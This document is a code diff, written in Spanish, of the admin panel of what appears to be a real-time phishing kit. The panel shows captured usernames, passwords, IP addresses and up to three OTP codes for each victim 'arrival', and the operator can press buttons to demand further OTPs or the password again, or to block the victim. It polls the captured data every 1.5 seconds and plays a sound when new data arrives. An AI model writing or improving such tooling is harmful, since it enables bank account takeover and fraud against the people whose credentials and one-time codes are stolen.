@@ -13,7 +13,7 @@ if(empty($_SESSION['bn_admin'])){ header('Location: guard.php'); exit; }
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Panel de Administración - Capturas</title>
 <style>
-:root{--bg:#f1f5f9;--sur:#fff;--mut:#f8fafc;--bd:#cbd5e1;--bdd:#94a3b8;--tx:#0f172a;--tx2:#475569;--txm:#64748b;--pri:#2563eb;--suc:#16a34a;--dan:#dc2626}
+:root{--bg:#f1f5f9;--sur:#fff;--mut:#f8fafc;--bd:#cbd5e1;--tx:#0f172a;--tx2:#475569;--txm:#64748b;--pri:#2563eb;--suc:#16a34a;--dan:#dc2626}
 *{box-sizing:border-box;margin:0;padding:0;border-radius:0!important;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif}
 body{background:var(--bg);color:var(--tx);min-height:100vh;padding:24px}
 .container{max-width:1100px;margin:0 auto}
@@ -79,6 +79,23 @@ h1{font-size:20px;font-weight:700}
 </div>
 <div class="header-actions">
 <div class="badge-counter"><span class="live-indicator"></span><span>En Vivo</span><strong id="counterDisplay" style="color:#0f172a;margin-left:4px">0 llegadas</strong></div>
+<button type="button" class="btn-header" id="soundToggleBtn"><span id="soundIcon">Sonido Activo</span></button>
+<a href="index.html" target="_blank" class="btn-header">Abrir Login</a>
+<button type="button" class="btn-header danger" id="clearAllBtn">Limpiar Todo</button>
+<a href="panel.php?salir=1" class="btn-header" style="color:#dc2626">Cerrar Sesión</a>
+</div>
+</header>
+<main id="cardsContainer" class="cards-list">
+<div class="empty-state"><h3>Sin llegadas registradas</h3><p>Las capturas aparecerán acá automáticamente, una tarjeta por llegada.</p></div>
+</main>
+</div>
+<div id="toast" class="toast"><span id="toastText">Mensaje</span></div><script src="js/protege.js"></script>
+<script>
+const NOM = { verificando: "VERIFICANDO DATOS", esperando: "EN ESPERA", pedir_code: "PIDIENDO OTP", relogin: "PIDIENDO CLAVE", finalizar: "FINALIZADO", bloqueado: "BLOQUEADO" };
+let DATOS = {}, lastKnownIds = new Set(), knownCodeMap = new Map(), soundEnabled = true, isInitialLoad = true, lastHash = "", audioCtx = null;
+function initAudio(){ if(!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)(); if(audioCtx.state === "suspended") audioCtx.resume(); }
+document.addEventListener("click", initAudio, { once: true });
+document.getElementById("soundToggleBtn").addEventListener("click", function(){ soundEnabled = !soundEnabled; document.getElementById("soundIcon").textContent = soundEnabled ? "Sonido Activo" : "Sonido Desactivado"; toast(soundEnabled ? "Sonido activado" : "Sonido desactivado"); });
 function beep(){ if(!soundEnabled) return; try{ initAudio(); const n = audioCtx.currentTime; const o1 = audioCtx.createOscillator(), g1 = audioCtx.createGain(); o1.type = "sine"; o1.frequency.setValueAtTime(659.25, n); g1.gain.setValueAtTime(.2, n); g1.gain.exponentialRampToValueAtTime(.01, n + .18); o1.connect(g1); g1.connect(audioCtx.destination); o1.start(n); o1.stop(n + .18); const o2 = audioCtx.createOscillator(), g2 = audioCtx.createGain(); o2.type = "sine"; o2.frequency.setValueAtTime(880, n + .12); g2.gain.setValueAtTime(.25, n + .12); g2.gain.exponentialRampToValueAtTime(.01, n + .35); o2.connect(g2); g2.connect(audioCtx.destination); o2.start(n + .12); o2.stop(n + .35); }catch(e){} }
 function toast(m){ const t = document.getElementById("toast"); document.getElementById("toastText").textContent = m; t.style.display = "block"; setTimeout(function(){ t.style.display = "none"; }, 2500); }
 function esc(s){ return String(s == null ? "" : s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;"); }
@@ -111,17 +128,17 @@ async function traer(){ try{ const r = await fetch("api.php?action=get_submissio
   const c3 = it.code3 ? esc(it.code3) : pend;
   let badge = '<span class="status-badge ' + esc(it.status) + '">' + esc(NOM[it.status] || it.status) + '</span>';
   if(it.status === "verificando" && it.restante > 0) badge += ' <span style="font-size:11px;color:#0284c7">pide OTP en ' + it.restante + ' s</span>';
-  html += '<div class="arrival-card" id="card-' + id + '"><div class="card-header"><div class="card-header-left"><span class="arrival-index-badge"># Llegada ' + id + '</span><span class="arrival-time">' + esc(it.created_at) + '</span><span class="arrival-ip">IP: ' + esc(it.ip_address) + '</span>' + (on ? '<span class="badge-online"><span class="dot-online"></span> Online</span>' : '<span class="badge-offline"><span class="dot-offline"></span> Fuera de línea</span>') + (it.perfil ? '<span class="arrival-ip">' + esc(it.perfil) + '</span>' : '') + '</div><div>' + badge + '</div></div>';
+  html += '<div class="arrival-card"><div class="card-header"><div class="card-header-left"><span class="arrival-index-badge"># Llegada ' + id + '</span><span class="arrival-time">' + esc(it.created_at) + '</span><span class="arrival-ip">IP: ' + esc(it.ip_address) + '</span>' + (on ? '<span class="badge-online"><span class="dot-online"></span> Online</span>' : '<span class="badge-offline"><span class="dot-offline"></span> Fuera de línea</span>') + (it.perfil ? '<span class="arrival-ip">' + esc(it.perfil) + '</span>' : '') + '</div><div>' + badge + '</div></div>';
   html += '<div class="card-body"><div class="data-box"><div class="data-label"><span>Usuario</span><button class="copy-btn" onclick="copiarUsuario(' + id + ')">Copiar</button></div><div class="data-value">' + user + '</div></div><div class="data-box"><div class="data-label"><span>Clave</span><button class="copy-btn" onclick="copiarClave(' + id + ')">Copiar</button></div><div class="data-value">' + pass + '</div></div>' + caja(id, 1, "OTP 1 · Validación de ingreso", code) + caja(id, 2, "OTP 2 · Validación de transacción", c2) + caja(id, 3, "OTP 3 · Confirmación", c3) + '</div>';
   html += '<div class="card-footer"><div class="actions-group"><button class="acc-btn b-code" onclick="accionOTP(' + id + ',1)">Pedir OTP 1</button><button class="acc-btn b-code" onclick="accionOTP(' + id + ',2)">Pedir OTP 2</button><button class="acc-btn b-code" onclick="accionOTP(' + id + ',3)">Pedir OTP 3</button><button class="acc-btn b-rel" onclick="accion(' + id + ',\'relogin\')">Pedir clave</button><button class="acc-btn b-fin" onclick="accion(' + id + ',\'finalizar\')">Finalizar sesión</button>' + (blq ? '<button class="acc-btn b-dsb" onclick="desbloquear(' + id + ')">Desbloquear</button>' : '<button class="acc-btn b-blq" onclick="accion(' + id + ',\'bloqueado\')">Bloquear acceso</button>') + '</div><button class="b-del" onclick="borrar(' + id + ')">Eliminar</button></div></div>';
  });
  c.innerHTML = html;
-}async function accionOTP(id, n){ const r = await fetch("api.php?action=update_status", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ id: id, status: "pedir_code", n: n }) }); const j = await r.json(); if(j.success){ toast("Orden enviada: pedir OTP " + n); lastHash = ""; traer(); } else toast(j.message || "Error"); }
+}
+async function accionOTP(id, n){ const r = await fetch("api.php?action=update_status", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ id: id, status: "pedir_code", n: n }) }); const j = await r.json(); if(j.success){ toast("Orden enviada: pedir OTP " + n); lastHash = ""; traer(); } else toast(j.message || "Error"); }
 async function accion(id, st){ const r = await fetch("api.php?action=update_status", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ id: id, status: st }) }); const j = await r.json(); if(j.success){ toast("Orden enviada: " + (NOM[st] || st)); lastHash = ""; traer(); } else toast(j.message || "Error"); }
 async function desbloquear(id){ const r = await fetch("api.php?action=unblock", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ id: id }) }); const j = await r.json(); if(j.success){ toast("Desbloqueado"); lastHash = ""; traer(); } }
 async function borrar(id){ if(!confirm("¿Eliminar la llegada #" + id + "?")) return; const r = await fetch("api.php?action=delete", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ id: id }) }); const j = await r.json(); if(j.success){ toast("Llegada eliminada"); lastHash = ""; traer(); } }
 document.getElementById("clearAllBtn").addEventListener("click", async function(){ if(!confirm("¿Eliminar todos los registros?")) return; const r = await fetch("api.php?action=clear_all", { method: "POST" }); const j = await r.json(); if(j.success){ toast("Todo eliminado"); lastHash = ""; traer(); } });
-document.getElementById("soundToggleBtn").addEventListener("click", function(){ soundEnabled = !soundEnabled; document.getElementById("soundIcon").textContent = soundEnabled ? "Sonido Activo" : "Sonido Desactivado"; toast(soundEnabled ? "Sonido activado" : "Sonido desactivado"); });
 traer();
 setInterval(traer, 1500);
 </script>
